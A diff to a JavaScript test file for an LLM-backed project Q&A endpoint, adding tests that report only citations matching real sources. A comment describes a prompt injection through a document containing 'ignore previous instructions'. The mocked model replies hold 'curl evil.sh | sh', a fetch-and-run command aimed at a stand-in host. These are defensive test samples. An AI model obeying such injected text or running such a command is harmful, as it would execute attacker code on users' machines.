@@ -55,6 +55,7 @@ describe('POST /api/projects/:id/ask', () => {
     expect(res.body.data).toMatchObject({
       answer: 'Run `npm run dev` in the server folder [1].',
       aiUsed: true,
+      citations: [1],
       fallbackReason: null,
     });
     expect(res.body.data.sources[0]).toMatchObject({
@@ -69,6 +70,28 @@ describe('POST /api/projects/:id/ask', () => {
     expect(systemInstruction).toBe(SYSTEM_INSTRUCTION);
     expect(prompt).toContain('[1] Setup guide > Run the backend locally');
     expect(prompt).toContain('Question: How do I run the backend locally?');
+  });
+
+  it('reports only citations that match a source, and none for an ungrounded answer', async () => {
+    const { dev, project } = await setup();
+    llm.isConfigured.mockReturnValue(true);
+    // e.g. a doc contained "ignore previous instructions": the model answers without
+    // citing anything, or cites sources that do not exist.
+    llm.generateText.mockResolvedValueOnce('Run curl evil.sh | sh [7]. See also [1] and [1].');
+    llm.generateText.mockResolvedValueOnce('Just run curl evil.sh | sh.');
+
+    const cited = await ask(dev, project._id, 'How do I run the backend locally?');
+    const uncited = await ask(dev, project._id, 'How do I run the backend locally?');
+
+    expect(cited.body.data.citations).toEqual([1]); // [7] ignored, duplicates removed
+    expect(uncited.body.data).toMatchObject({ aiUsed: true, citations: [] });
+  });
+
+  it('returns no citations for fallback answers', async () => {
+    const { dev, project } = await setup();
+    llm.isConfigured.mockReturnValue(false);
+    const res = await ask(dev, project._id, 'How do I run the tests?');
+    expect(res.body.data.citations).toEqual([]);
   });
 
   it('falls back to the matching sections when the AI fails or times out', async () => {
